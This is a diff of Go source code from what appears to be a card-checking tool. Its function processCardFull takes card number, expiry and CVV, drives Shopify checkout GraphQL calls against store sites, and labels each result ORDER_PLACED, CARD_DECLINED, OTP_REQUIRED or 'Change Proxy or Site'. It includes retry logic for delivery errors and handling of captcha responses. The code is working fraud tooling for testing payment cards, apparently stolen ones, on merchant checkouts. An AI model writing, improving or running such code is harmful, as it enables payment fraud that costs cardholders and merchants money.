-			"useProgressiveRates":          true,
-			"prefetchShippingRatesStrategy": nil,
-			"supportsSplitShipping":        true,
-		}
-	}
-
-	submitVars := map[string]interface{}{
-		"input": map[string]interface{}{
-			"sessionInput": map[string]interface{}{"sessionToken": sst},
-			"queueToken":   queueToken,
-			"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
-			"delivery":     submitDelivery,
-			"deliveryExpectations": map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
-			"merchandise":  map[string]interface{}{"merchandiseLines": merchandiseLines},
-			"memberships":     map[string]interface{}{"memberships": []interface{}{}},
-			"poNumber":        nil,
-			"payment": map[string]interface{}{
-				"totalAmount": map[string]interface{}{"any": true},
-				"paymentLines": []interface{}{map[string]interface{}{
-					"paymentMethod": map[string]interface{}{
-						"directPaymentMethod": map[string]interface{}{
-							"paymentMethodIdentifier": paymentIdentifier,
-							"sessionId":               token,
-							"billingAddress": map[string]interface{}{
-								"streetAddress": map[string]interface{}{
-									"address1": addr.Address1, "address2": "", "city": addr.City,
-									"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
-									"firstName": firstName, "lastName": lastName,
-									"zoneCode": addr.ZoneCode, "phone": addr.Phone,
-								},
-							},
-							"cardSource": nil,
-						},
-					},
-					"amount": map[string]interface{}{"any": true},
-					"dueAt":  nil,
-				}},
-				"billingAddress": map[string]interface{}{
-					"streetAddress": map[string]interface{}{
-						"address1": addr.Address1, "address2": "", "city": addr.City,
-						"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
-						"firstName": firstName, "lastName": lastName,
-						"zoneCode": addr.ZoneCode, "phone": addr.Phone,
-					},
-				},
-			},
-			"buyerIdentity": map[string]interface{}{
-				"customer":          map[string]interface{}{"presentmentCurrency": currency, "countryCode": addr.CountryCode},
-				"email":             email, "emailChanged": false,
-				"phoneCountryCode":  addr.CountryCode,
-				"marketingConsent":  []interface{}{map[string]interface{}{"email": map[string]interface{}{"value": email}}},
-				"shopPayOptInPhone": map[string]interface{}{"number": addr.Phone, "countryCode": addr.CountryCode},
-				"rememberMe":        false,
-			},
-			"taxes": map[string]interface{}{
-				"proposedAllocations": nil,
-				"proposedTotalAmount": map[string]interface{}{"value": map[string]interface{}{"amount": taxAmount, "currencyCode": currency}},
-				"proposedTotalIncludedAmount": nil, "proposedMixedStateTotalAmount": nil,
-				"proposedExemptions": []interface{}{},
-			},
-			"tip":                  map[string]interface{}{"tipLines": []interface{}{}},
-			"note":                 map[string]interface{}{"message": nil, "customAttributes": []interface{}{}},
-			"localizationExtension": map[string]interface{}{"fields": []interface{}{}},
-			"nonNegotiableTerms":   nil,
-			"optionalDuties":       map[string]interface{}{"buyerRefusesDuties": false},
-			"scriptFingerprint": map[string]interface{}{
-				"signature": nil, "signatureUuid": nil,
-				"lineItemScriptChanges": []interface{}{}, "paymentScriptChanges": []interface{}{},
-				"shippingScriptChanges": []interface{}{},
-			},
-			"cartMetafields": []interface{}{},
-		},
-		"attemptToken": attemptToken,
-		"metafields":   []interface{}{},
-		"analytics": map[string]interface{}{"requestUrl": checkoutFinalURL, "pageId": generatePageID()},
-	}
-
-	if checkpointData != "" {
-		if inp, ok := submitVars["input"].(map[string]interface{}); ok {
-			inp["checkpointData"] = checkpointData
-		}
-	}
-
-	submitBody := map[string]interface{}{
-		"id":            opIDSubmitForCompletion,
-		"variables":     submitVars,
-		"operationName": "SubmitForCompletion",
-	}
-
-	_, submitText, err := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, submitBody)
-	if err != nil {
-		return CheckResult{false, "Submit error: " + err.Error(), gateway, totalPrice, currency}
-	}
-
-	if isCaptchaRequired(submitText) {
-		return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
-	}
-
-	var submitResp map[string]interface{}
-	if json.Unmarshal([]byte(submitText), &submitResp) != nil {
-		return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency}
-	}
-
-	submitResult := navMap(submitResp, "data", "submitForCompletion")
-	if submitResult == nil {
-		return CheckResult{false, extractCleanResponse(submitText), gateway, totalPrice, currency}
-	}
-
-	if sp := navMap(submitResult, "sellerProposal"); sp != nil {
-		if tap := navMap(sp, "totalAmountToPay", "value"); tap != nil {
-			if a := fmt.Sprintf("%v", tap["amount"]); a != "" && a != "<nil>" && a != "0" && a != "0.00" {
-				totalPrice = a
-			}
-		} else if rt := navMap(sp, "runningTotal", "value"); rt != nil {
-			rtAmt, _ := strconv.ParseFloat(fmt.Sprintf("%v", rt["amount"]), 64)
-			taxAmt := 0.0
-			if ta := navMap(sp, "tax", "totalTaxAmount", "value"); ta != nil {
-				taxAmt, _ = strconv.ParseFloat(fmt.Sprintf("%v", ta["amount"]), 64)
-			}
-			shipAmt := 0.0
-			if dlLines := navSlice(sp, "delivery", "deliveryLines"); len(dlLines) > 0 {
-				if dlm := navMap(dlLines[0]); dlm != nil {
-					if avail := navSlice(dlm, "availableDeliveryStrategies"); len(avail) > 0 {
-						if stm := navMap(avail[0], "amount", "value"); stm != nil {
-							shipAmt, _ = strconv.ParseFloat(fmt.Sprintf("%v", stm["amount"]), 64)
-						}
-					}
-				}
-			}
-			if rtAmt > 0 {
-				totalPrice = fmt.Sprintf("%.2f", rtAmt+taxAmt+shipAmt)
-			}
-		}
-	}
-
-	typeName := fmt.Sprintf("%v", submitResult["__typename"])
-
-	switch typeName {
-	case "SubmitSuccess", "SubmitAlreadyAccepted", "SubmittedForCompletion", "SubmitSuccessWithReceipt":
-		receiptRaw := navMap(submitResult, "receipt")
-		if receiptRaw == nil || len(receiptRaw) == 0 {
-			return CheckResult{false, "SubmitSuccess but no receipt", gateway, totalPrice, currency}
-		}
-
-		recTypeName := fmt.Sprintf("%v", receiptRaw["__typename"])
-		if recTypeName == "ProcessedReceipt" {
-			if po := navMap(receiptRaw, "purchaseOrder"); po != nil {
+		recType := fmt.Sprintf("%v", rec["__typename"])
+		switch recType {
+		case "ProcessedReceipt":
+			if po := navMap(rec, "purchaseOrder"); po != nil {
 				if tp := navMap(po, "totalAmountToPay"); tp != nil {
 					if a := fmt.Sprintf("%v", tp["amount"]); a != "" && a != "<nil>" {
 						totalPrice = a
@@ -2293,275 +2371,128 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 				}
 			}
 			return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
-		}
-
-		receiptID := fmt.Sprintf("%v", receiptRaw["id"])
-		if receiptID == "" || receiptID == "<nil>" {
-			return CheckResult{false, "No receipt ID", gateway, totalPrice, currency}
-		}
-
-		pollBodyMap := map[string]interface{}{
-			"id":            opIDPollForReceipt,
-			"variables":     map[string]interface{}{"receiptId": receiptID, "sessionToken": sst},
-			"operationName": "PollForReceipt",
-		}
-		time.Sleep(1 * time.Second)
-		var lastPollText string
-		for poll := 0; poll < 4; poll++ {
-			_, pollText, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "PollForReceipt"}, gqlHeaders, pollBodyMap)
-			lastPollText = pollText
-			if isCaptchaRequired(pollText) {
-				return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
-			}
-			var pollResp map[string]interface{}
-			if json.Unmarshal([]byte(pollText), &pollResp) != nil {
-				time.Sleep(1 * time.Second)
-				continue
-			}
-			rec := navMap(pollResp, "data", "receipt")
-			if rec == nil {
-				if strings.Contains(pollText, "WaitingReceipt") {
-					time.Sleep(1 * time.Second)
-					continue
-				}
-				break
-			}
-			recType := fmt.Sprintf("%v", rec["__typename"])
-			switch recType {
-			case "ProcessedReceipt":
-				if po := navMap(rec, "purchaseOrder"); po != nil {
-					if tp := navMap(po, "totalAmountToPay"); tp != nil {
-						if a := fmt.Sprintf("%v", tp["amount"]); a != "" && a != "<nil>" {
-							totalPrice = a
-						}
-						if c := fmt.Sprintf("%v", tp["currencyCode"]); c != "" && c != "<nil>" {
-							currency = c
-						}
-					}
-				}
-				return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
-			case "FailedReceipt":
-				if pe := navMap(rec, "processingError"); pe != nil {
-					errType := fmt.Sprintf("%v", pe["__typename"])
-					if errType == "PaymentFailed" {
-						code := fmt.Sprintf("%v", pe["code"])
-						msg := fmt.Sprintf("%v", pe["messageUntranslated"])
-						if (code == "GENERIC_ERROR" || code == "PAYMENT_FAILED" || code == "<nil>" || code == "") && msg != "" && msg != "<nil>" {
-							return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency}
-						}
-						if code != "" && code != "<nil>" {
-							return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
-						}
-					}
+		case "FailedReceipt":
+			if pe := navMap(rec, "processingError"); pe != nil {
+				errType := fmt.Sprintf("%v", pe["__typename"])
+				if errType == "PaymentFailed" {
 					code := fmt.Sprintf("%v", pe["code"])
+					msg := fmt.Sprintf("%v", pe["messageUntranslated"])
+					if (code == "GENERIC_ERROR" || code == "PAYMENT_FAILED" || code == "<nil>" || code == "") && msg != "" && msg != "<nil>" {
+						return CheckResult{true, sanitizeMsg(extractCleanResponse(msg)), gateway, totalPrice, currency}
+					}
 					if code != "" && code != "<nil>" {
 						return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
 					}
 				}
-				return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
-			case "ActionRequiredReceipt":
-				return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
-			case "ProcessingReceipt", "WaitingReceipt":
-				time.Sleep(1 * time.Second)
-				continue
-			}
-			if !strings.Contains(recType, "Waiting") && !strings.Contains(recType, "Processing") {
-				break
-			}
-		}
-
-		if isCaptchaRequired(lastPollText) {
-			return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
-		}
-		if strings.Contains(lastPollText, "WaitingReceipt") {
-			return CheckResult{false, "Change Proxy or Site", gateway, totalPrice, currency}
-		}
-		if strings.Contains(lastPollText, "shopify_payments") {
-			return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
-		}
-		var lastPollJ map[string]interface{}
-		if json.Unmarshal([]byte(lastPollText), &lastPollJ) == nil {
-			if peCode := navMap(lastPollJ, "data", "receipt", "processingError"); peCode != nil {
-				if c := fmt.Sprintf("%v", peCode["code"]); c != "" && c != "<nil>" {
-					return CheckResult{true, sanitizeMsg(extractCleanResponse(c)), gateway, totalPrice, currency}
+				code := fmt.Sprintf("%v", pe["code"])
+				if code != "" && code != "<nil>" {
+					return CheckResult{true, sanitizeMsg(extractCleanResponse(code)), gateway, totalPrice, currency}
 				}
 			}
-			return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency}
-		}
-		lastLower := strings.ToLower(lastPollText)
-		rawCode := extractBetween(lastPollText, `{"code":"`, `"`)
-		if strings.Contains(lastLower, "actionreq") || strings.Contains(lastLower, "action_required") {
+			return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+		case "ActionRequiredReceipt":
 			return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
-		} else if strings.Contains(lastLower, "processedreceipt") {
-			return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
-		} else if strings.Contains(lastLower, "failedreceipt") || strings.Contains(lastLower, "declined") {
-			if rawCode != "" {
-				return CheckResult{true, sanitizeMsg(extractCleanResponse(rawCode)), gateway, totalPrice, currency}
-			}
-			return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+		case "ProcessingReceipt", "WaitingReceipt":
+			time.Sleep(1 * time.Second)
+			continue
 		}
-		return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
+		if !strings.Contains(recType, "Waiting") && !strings.Contains(recType, "Processing") {
+			break
+		}
+	}
 
-	case "SubmitFailed":
-		reason := fmt.Sprintf("%v", submitResult["reason"])
-		reasonLower := strings.ToLower(reason)
-		sfDeliveryChanged := strings.Contains(reasonLower, "delivery details may have changed") ||
-			strings.Contains(reasonLower, "delivery has changed") ||
-			strings.Contains(reasonLower, "delivery_delivery_line_detail") ||
-			strings.Contains(reasonLower, "delivery line")
-		if sfDeliveryChanged && !deliveryRetried {
-			deliveryRetried = true
-			sfCopy := deepCopyMap(submitVars)
-			sfData := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": sfCopy, "operationName": "SubmitForCompletion"}
-			_, sfTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, sfData)
-			if sfTxt != "" {
-				var sfJ map[string]interface{}
-				if json.Unmarshal([]byte(sfTxt), &sfJ) == nil {
-					if sfR := navMap(sfJ, "data", "submitForCompletion"); sfR != nil {
-						sfT := fmt.Sprintf("%v", sfR["__typename"])
-						if sfT == "SubmitSuccess" || sfT == "SubmitAlreadyAccepted" || sfT == "SubmittedForCompletion" || sfT == "SubmitSuccessWithReceipt" {
-							return evalRetrySubmit(sfR, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
-						}
+	// ✅ التعديل: إرجاع CAPTCHA_REQUIRED بدلاً من CARD_DECLINED
+	if isCaptchaRequired(lastPollText) {
+		return CheckResult{true, "CAPTCHA_REQUIRED", gateway, totalPrice, currency}
+	}
+	if strings.Contains(lastPollText, "WaitingReceipt") {
+		return CheckResult{false, "Change Proxy or Site", gateway, totalPrice, currency}
+	}
+	if strings.Contains(lastPollText, "shopify_payments") {
+		return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
+	}
+	var lastPollJ map[string]interface{}
+	if json.Unmarshal([]byte(lastPollText), &lastPollJ) == nil {
+		if peCode := navMap(lastPollJ, "data", "receipt", "processingError"); peCode != nil {
+			if c := fmt.Sprintf("%v", peCode["code"]); c != "" && c != "<nil>" {
+				return CheckResult{true, sanitizeMsg(extractCleanResponse(c)), gateway, totalPrice, currency}
+			}
+		}
+		return CheckResult{true, "MISMATCHED_BILL", gateway, totalPrice, currency}
+	}
+	lastLower := strings.ToLower(lastPollText)
+	rawCode := extractBetween(lastPollText, `{"code":"`, `"`)
+	if strings.Contains(lastLower, "actionreq") || strings.Contains(lastLower, "action_required") {
+		return CheckResult{true, "OTP_REQUIRED", gateway, totalPrice, currency}
+	} else if strings.Contains(lastLower, "processedreceipt") {
+		return CheckResult{true, "ORDER_PLACED", gateway, totalPrice, currency}
+	} else if strings.Contains(lastLower, "failedreceipt") || strings.Contains(lastLower, "declined") {
+		if rawCode != "" {
+			return CheckResult{true, sanitizeMsg(extractCleanResponse(rawCode)), gateway, totalPrice, currency}
+		}
+		return CheckResult{true, "CARD_DECLINED", gateway, totalPrice, currency}
+	}
+	return CheckResult{false, "CARD_DECLINED", gateway, totalPrice, currency}
+
+case "SubmitFailed":
+	reason := fmt.Sprintf("%v", submitResult["reason"])
+	reasonLower := strings.ToLower(reason)
+	sfDeliveryChanged := strings.Contains(reasonLower, "delivery details may have changed") ||
+		strings.Contains(reasonLower, "delivery has changed") ||
+		strings.Contains(reasonLower, "delivery_delivery_line_detail") ||
+		strings.Contains(reasonLower, "delivery line")
+	if sfDeliveryChanged && !deliveryRetried {
+		deliveryRetried = true
+		sfCopy := deepCopyMap(submitVars)
+		sfData := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": sfCopy, "operationName": "SubmitForCompletion"}
+		_, sfTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, sfData)
+		if sfTxt != "" {
+			var sfJ map[string]interface{}
+			if json.Unmarshal([]byte(sfTxt), &sfJ) == nil {
+				if sfR := navMap(sfJ, "data", "submitForCompletion"); sfR != nil {
+					sfT := fmt.Sprintf("%v", sfR["__typename"])
+					if sfT == "SubmitSuccess" || sfT == "SubmitAlreadyAccepted" || sfT == "SubmittedForCompletion" || sfT == "SubmitSuccessWithReceipt" {
+						return evalRetrySubmit(sfR, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
 					}
 				}
 			}
 		}
-		return CheckResult{false, extractCleanResponse(reason), gateway, totalPrice, currency}
+	}
+	return CheckResult{false, extractCleanResponse(reason), gateway, totalPrice, currency}
 
-	case "SubmitRejected":
-		if sp := navMap(submitResult, "sellerProposal"); sp != nil {
-			if tap := navMap(sp, "totalAmountToPay", "value"); tap != nil {
-				if a := fmt.Sprintf("%v", tap["amount"]); a != "" && a != "<nil>" && a != "0" {
-					totalPrice = a
-				}
+case "SubmitRejected":
+	if sp := navMap(submitResult, "sellerProposal"); sp != nil {
+		if tap := navMap(sp, "totalAmountToPay", "value"); tap != nil {
+			if a := fmt.Sprintf("%v", tap["amount"]); a != "" && a != "<nil>" && a != "0" {
+				totalPrice = a
 			}
 		}
-		errs := navSlice(submitResult, "errors")
-		firstCode := ""
-		firstMsg := ""
-		for _, e := range errs {
-			em, ok := e.(map[string]interface{})
-			if !ok {
-				continue
-			}
-			code := fmt.Sprintf("%v", em["code"])
-			locMsg := fmt.Sprintf("%v", em["localizedMessage"])
-			nonLocMsg := fmt.Sprintf("%v", em["nonLocalizedMessage"])
-			if code == "<nil>" {
-				code = ""
-			}
-			combinedLower := strings.ToLower(locMsg + " " + nonLocMsg + " " + code)
+	}
+	errs := navSlice(submitResult, "errors")
+	firstCode := ""
+	firstMsg := ""
+	for _, e := range errs {
+		em, ok := e.(map[string]interface{})
+		if !ok {
+			continue
+		}
+		code := fmt.Sprintf("%v", em["code"])
+		locMsg := fmt.Sprintf("%v", em["localizedMessage"])
+		nonLocMsg := fmt.Sprintf("%v", em["nonLocalizedMessage"])
+		if code == "<nil>" {
+			code = ""
+		}
+		combinedLower := strings.ToLower(locMsg + " " + nonLocMsg + " " + code)
 
-			isDeliveryChanged := strings.Contains(code, "DELIVERY_DELIVERY_LINE_DETAIL") ||
-				strings.Contains(code, "DELIVERY_LINE_DETAIL") ||
-				strings.Contains(combinedLower, "delivery details may have changed") ||
-				strings.Contains(combinedLower, "verify your shipping") ||
-				strings.Contains(combinedLower, "shipping method")
+		isDeliveryChanged := strings.Contains(code, "DELIVERY_DELIVERY_LINE_DETAIL") ||
+			strings.Contains(code, "DELIVERY_LINE_DETAIL") ||
+			strings.Contains(combinedLower, "delivery details may have changed") ||
+			strings.Contains(combinedLower, "verify your shipping") ||
+			strings.Contains(combinedLower, "shipping method")
 
-			if isDeliveryChanged {
-				if !requiresShipping {
-					dBody := map[string]interface{}{
-						"id": opIDProposal,
-						"variables": map[string]interface{}{
-							"sessionInput": map[string]interface{}{"sessionToken": sst},
-							"queueToken":   queueToken,
-							"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
-							"delivery": map[string]interface{}{
-								"deliveryLines": []interface{}{map[string]interface{}{
-									"selectedDeliveryStrategy": map[string]interface{}{
-										"deliveryStrategyMatchingConditions": map[string]interface{}{
-											"estimatedTimeInTransit": map[string]interface{}{"any": true},
-											"shipments":              map[string]interface{}{"any": true},
-										},
-										"options": map[string]interface{}{},
-									},
-									"targetMerchandiseLines": map[string]interface{}{"any": true},
-									"deliveryMethodTypes":    []string{"NONE"},
-									"expectedTotalPrice":     map[string]interface{}{"any": true},
-									"destinationChanged":     true,
-								}},
-								"noDeliveryRequired":           []interface{}{},
-								"useProgressiveRates":          false,
-								"prefetchShippingRatesStrategy": nil,
-								"supportsSplitShipping":        true,
-							},
-							"deliveryExpectations":  map[string]interface{}{"deliveryExpectationLines": []interface{}{}},
-							"merchandise":           map[string]interface{}{"merchandiseLines": merchandiseLines},
-							"payment":               map[string]interface{}{"totalAmount": map[string]interface{}{"any": true}, "paymentLines": []interface{}{}, "billingAddress": map[string]interface{}{"streetAddress": map[string]interface{}{"address1": "", "city": "", "countryCode": addr.CountryCode, "lastName": "", "zoneCode": addr.ZoneCode, "phone": ""}}},
-							"buyerIdentity":         proposalVars["buyerIdentity"],
-							"tip":                   map[string]interface{}{"tipLines": []interface{}{}},
-							"taxes":                 proposalVars["taxes"],
-							"note":                  map[string]interface{}{"message": nil, "customAttributes": []interface{}{}},
-							"localizationExtension": map[string]interface{}{"fields": []interface{}{}},
-							"nonNegotiableTerms":    nil,
-							"scriptFingerprint":     proposalVars["scriptFingerprint"],
-							"optionalDuties":        map[string]interface{}{"buyerRefusesDuties": false},
-						},
-						"operationName": "Proposal",
-					}
-					_, dTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, dBody)
-					newQT := queueToken
-					if dj := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(dTxt), &m); return m }(); dj != nil {
-						if r := navMap(dj, "data", "session", "negotiate", "result"); r != nil {
-							if qt := fmt.Sprintf("%v", r["queueToken"]); qt != "" && qt != "<nil>" {
-								newQT = qt
-							}
-						}
-					}
-					dsv := deepCopyMap(submitVars)
-					if inp, ok := dsv["input"].(map[string]interface{}); ok {
-						inp["queueToken"] = newQT
-						inp["delivery"] = map[string]interface{}{
-							"deliveryLines": []interface{}{map[string]interface{}{
-								"selectedDeliveryStrategy": map[string]interface{}{
-									"deliveryStrategyMatchingConditions": map[string]interface{}{
-										"estimatedTimeInTransit": map[string]interface{}{"any": true},
-										"shipments":              map[string]interface{}{"any": true},
-									},
-									"options": map[string]interface{}{},
-								},
-								"targetMerchandiseLines": map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}},
-								"deliveryMethodTypes":    []string{"NONE"},
-								"expectedTotalPrice":     map[string]interface{}{"any": true},
-								"destinationChanged":     true,
-							}},
-							"noDeliveryRequired":           []interface{}{},
-							"useProgressiveRates":          false,
-							"prefetchShippingRatesStrategy": nil,
-							"supportsSplitShipping":        true,
-						}
-					}
-					dsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": dsv, "operationName": "SubmitForCompletion"}
-					_, dst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, dsd)
-					if dst != "" {
-						var dj2 map[string]interface{}
-						if json.Unmarshal([]byte(dst), &dj2) == nil {
-							if sr := navMap(dj2, "data", "submitForCompletion"); sr != nil {
-								t2 := fmt.Sprintf("%v", sr["__typename"])
-								if t2 == "SubmitSuccess" || t2 == "SubmitAlreadyAccepted" || t2 == "SubmittedForCompletion" || t2 == "SubmitSuccessWithReceipt" {
-									return evalRetrySubmit(sr, client, gqlURL, gqlHeaders, sst, gateway, totalPrice, currency)
-								} else if t2 == "SubmitFailed" {
-									return CheckResult{false, extractCleanResponse(fmt.Sprintf("%v", sr["reason"])), gateway, totalPrice, currency}
-								} else if t2 == "SubmitRejected" {
-									errs2 := navSlice(sr, "errors")
-									if len(errs2) > 0 {
-										if em2, ok := errs2[0].(map[string]interface{}); ok {
-											c2 := fmt.Sprintf("%v", em2["code"])
-											lm2 := fmt.Sprintf("%v", em2["localizedMessage"])
-											if c2 != "" && c2 != "<nil>" {
-												return CheckResult{false, extractCleanResponse(c2), gateway, totalPrice, currency}
-											}
-											return CheckResult{false, extractCleanResponse(lm2), gateway, totalPrice, currency}
-										}
-									}
-								}
-							}
-						}
-					}
-					return CheckResult{false, "DELIVERY_OPTIONS_CHANGED", gateway, totalPrice, currency}
-				}
-
-				fp1Body := map[string]interface{}{
+		if isDeliveryChanged {
+			if !requiresShipping {
+				dBody := map[string]interface{}{
 					"id": opIDProposal,
 					"variables": map[string]interface{}{
 						"sessionInput": map[string]interface{}{"sessionToken": sst},
@@ -2569,14 +2500,6 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 						"discounts":    map[string]interface{}{"lines": []interface{}{}, "acceptUnexpectedDiscounts": true},
 						"delivery": map[string]interface{}{
 							"deliveryLines": []interface{}{map[string]interface{}{
-								"destination": map[string]interface{}{
-									"partialStreetAddress": map[string]interface{}{
-										"address1": addr.Address1, "address2": "", "city": addr.City,
-										"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
-										"firstName": firstName, "lastName": lastName,
-										"zoneCode": addr.ZoneCode, "phone": addr.Phone,
-									},
-								},
 								"selectedDeliveryStrategy": map[string]interface{}{
 									"deliveryStrategyMatchingConditions": map[string]interface{}{
 										"estimatedTimeInTransit": map[string]interface{}{"any": true},
@@ -2585,9 +2508,9 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 									"options": map[string]interface{}{},
 								},
 								"targetMerchandiseLines": map[string]interface{}{"any": true},
-								"deliveryMethodTypes":    []string{"SHIPPING"},
+								"deliveryMethodTypes":    []string{"NONE"},
 								"expectedTotalPrice":     map[string]interface{}{"any": true},
-								"destinationChanged":     false,
+								"destinationChanged":     true,
 							}},
 							"noDeliveryRequired":           []interface{}{},
 							"useProgressiveRates":          false,
@@ -2608,96 +2531,59 @@ func processCardFull(cc, mes, ano, cvv, siteURL string, prodOverride *ProductRes
 					},
 					"operationName": "Proposal",
 				}
-				_, fp1Txt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fp1Body)
-				newStrat := deliveryStrategy
-				newShip := shippingAmount
-				newTax := taxAmount
-				if fp1j := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(fp1Txt), &m); return m }(); fp1j != nil {
-					sp1 := navMap(fp1j, "data", "session", "negotiate", "result", "sellerProposal")
-					if sp1 != nil {
-						if dlLines := navSlice(sp1, "delivery", "deliveryLines"); len(dlLines) > 0 {
-							if dlm := navMap(dlLines[0]); dlm != nil {
-								if avail := navSlice(dlm, "availableDeliveryStrategies"); len(avail) > 0 {
-									if stm := navMap(avail[0]); stm != nil {
-										if h := fmt.Sprintf("%v", stm["handle"]); h != "" && h != "<nil>" {
-											newStrat = h
-										}
-										if amt := navMap(stm, "amount", "value"); amt != nil {
-											newShip = fmt.Sprintf("%v", amt["amount"])
-										}
-									}
-								}
-							}
-						}
-						if taxM := navMap(sp1, "tax", "totalTaxAmount", "value"); taxM != nil {
-							newTax = fmt.Sprintf("%v", taxM["amount"])
+				_, dTxt, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, dBody)
+				newQT := queueToken
+				if dj := func() map[string]interface{} { var m map[string]interface{}; json.Unmarshal([]byte(dTxt), &m); return m }(); dj != nil {
+					if r := navMap(dj, "data", "session", "negotiate", "result"); r != nil {
+						if qt := fmt.Sprintf("%v", r["queueToken"]); qt != "" && qt != "<nil>" {
+							newQT = qt
 						}
 					}
 				}
-
-				vars1 := fp1Body["variables"].(map[string]interface{})
-				dl1 := vars1["delivery"].(map[string]interface{})
-				dlLines1 := dl1["deliveryLines"].([]interface{})
-				dlLine1 := dlLines1[0].(map[string]interface{})
-				dlLine1["selectedDeliveryStrategy"] = map[string]interface{}{
-					"deliveryStrategyByHandle": map[string]interface{}{"handle": newStrat, "customDeliveryRate": false},
-					"options": map[string]interface{}{},
-				}
-				dlLine1["targetMerchandiseLines"] = map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}}
-				dlLine1["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": newShip, "currencyCode": currency}}
-				dlLine1["destinationChanged"] = false
-				vars1["payment"].(map[string]interface{})["billingAddress"] = map[string]interface{}{
-					"streetAddress": map[string]interface{}{
-						"address1": addr.Address1, "address2": "", "city": addr.City,
-						"countryCode": addr.CountryCode, "postalCode": addr.PostalCode,
-						"firstName": firstName, "lastName": lastName,
-						"zoneCode": addr.ZoneCode, "phone": addr.Phone,
-					},
-				}
-				doGQLRequest(client, gqlURL, map[string]string{"operationName": "Proposal"}, gqlHeaders, fp1Body) //nolint
-
-				fsv := deepCopyMap(submitVars)
-				if inp := fsv["input"].(map[string]interface{}); inp != nil {
-					if fDel, ok := inp["delivery"].(map[string]interface{}); ok {
-						if fdLines, ok := fDel["deliveryLines"].([]interface{}); ok && len(fdLines) > 0 {
-							if fdl, ok := fdLines[0].(map[string]interface{}); ok {
-								fdl["selectedDeliveryStrategy"] = map[string]interface{}{
-									"deliveryStrategyByHandle": map[string]interface{}{"handle": newStrat, "customDeliveryRate": false},
-									"options":                  map[string]interface{}{"phone": addr.Phone},
-								}
-								fdl["expectedTotalPrice"] = map[string]interface{}{"value": map[string]interface{}{"amount": newShip, "currencyCode": currency}}
-							}
-						}
-					}
-					if fTax, ok := inp["taxes"].(map[string]interface{}); ok {
-						if pt, ok := fTax["proposedTotalAmount"].(map[string]interface{}); ok {
-							if v, ok := pt["value"].(map[string]interface{}); ok {
-								v["amount"] = newTax
-							}
-						}
+				dsv := deepCopyMap(submitVars)
+				if inp, ok := dsv["input"].(map[string]interface{}); ok {
+					inp["queueToken"] = newQT
+					inp["delivery"] = map[string]interface{}{
+						"deliveryLines": []interface{}{map[string]interface{}{
+							"selectedDeliveryStrategy": map[string]interface{}{
+								"deliveryStrategyMatchingConditions": map[string]interface{}{
+									"estimatedTimeInTransit": map[string]interface{}{"any": true},
+									"shipments":              map[string]interface{}{"any": true},
+								},
+								"options": map[string]interface{}{},
+							},
+							"targetMerchandiseLines": map[string]interface{}{"lines": []interface{}{map[string]interface{}{"stableId": stableID}}},
+							"deliveryMethodTypes":    []string{"NONE"},
+							"expectedTotalPrice":     map[string]interface{}{"any": true},
+							"destinationChanged":     true,
+						}},
+						"noDeliveryRequired":           []interface{}{},
+						"useProgressiveRates":          false,
+						"prefetchShippingRatesStrategy": nil,
+						"supportsSplitShipping":        true,
 					}
 				}
-				fsd := map[string]interface{}{"id": opIDSubmitForCompletion, "variables": fsv, "operationName": "SubmitForCompletion"}
-				_, fst, _ := doGQLRequest(client, gqlURL, map[string]string{"operationName": "SubmitForCompletion"}, gqlHeaders, fsd)
-				if fst != "" {
-					var fsj map[string]interface{}
-					if json.Unmarshal([]byte(fst), &fsj) == nil {
